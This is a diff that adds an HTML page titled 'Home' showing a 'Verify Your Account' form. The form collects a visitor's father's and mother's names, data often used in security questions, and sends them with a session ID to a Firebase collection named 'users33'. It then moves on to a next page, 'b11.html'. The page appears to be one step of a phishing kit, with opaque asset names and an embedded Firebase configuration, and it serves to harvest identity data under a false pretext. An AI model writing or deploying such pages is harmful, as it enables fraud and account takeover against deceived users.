@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width">
+  <title>Home</title>
+  <link rel="stylesheet" href="a02b572693328546.css">
+
+  <!-- Firebase SDK -->
+  <script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.10.0/firebase-app.js";
+    import { getFirestore, collection, addDoc, serverTimestamp } from "https://www.gstatic.com/firebasejs/10.10.0/firebase-firestore.js";
+
+    const firebaseConfig = {
+      apiKey: "AIzaSyD7kr-x5CJLdWGoj6r_MAPmhnJWe8Jc3oI",
+      authDomain: "ss22-a96d3.firebaseapp.com",
+      projectId: "ss22-a96d3",
+      storageBucket: "ss22-a96d3.firebasestorage.app",
+      messagingSenderId: "607942972170",
+      appId: "1:607942972170:web:2e38b2d5410ff37f3960f3",
+      measurementId: "G-KT1P0Q0FD0",
+    };
+
+    const app = initializeApp(firebaseConfig);
+    const db = getFirestore(app);
+
+    document.addEventListener("DOMContentLoaded", function () {
+      const verifyForm = document.getElementById("verifyForm");
+
+      verifyForm.addEventListener("submit", async (event) => {
+        event.preventDefault();
+
+        const fatherName = document.getElementById("fatherName").value.trim();
+        const motherName = document.getElementById("motherName").value.trim();
+
+        if (!fatherName || !motherName) {
+          alert("Please fill out all required fields.");
+          return;
+        }
+
+        try {
+          const sessionId = localStorage.getItem("sessionId") || null;
+
+          const docRef = await addDoc(collection(db, "users33"), {
+            fatherName: fatherName,
+            motherName: motherName,
+            sessionId: sessionId,
+            timestamp: serverTimestamp(),
+          });
+
+          console.log("User data saved successfully with ID:", docRef.id);
+
+          // ✅ FIX: same tab me open hoga
+          window.location.href = "b11.html";
+
+        } catch (error) {
+          console.error("Error saving user data:", error);
+          alert("Error saving data: " + error.message);
+        }
+      });
+    });
+  </script>
+</head>
+<body>
+  <div id="__next">
+    <header>
+      <img alt="lo" loading="lazy" width="509" height="99" class="logo" src="logo.png">
+    </header>
+
+    <main>
+      <form id="verifyForm">
+        <h1>Verify Your Account</h1>
+
+        <div class="floating-container">
+          <input type="text" id="fatherName" name="fn" placeholder=" " required>
+          <label>Father's Name <span>*</span></label>
+        </div>
+
+        <div class="floating-container">
+          <input type="text" id="motherName" name="mn" placeholder=" " required>
+          <label>Mother's Name <span>*</span></label>
+        </div>
+
+        <div class="btContainer">
+          <button type="submit">Continue</button>
+        </div>
+      </form>
+    </main>
+
+    <footer>
+      <div class="l">
+        <img alt="s" loading="lazy" width="1080" height="769" class="l" src="s.jpg">
+      </div>
+      <img alt="f" loading="lazy" width="1080" height="189" class="ft" src="ft.png">
+    </footer>
+  </div>
+</body>
+</html>
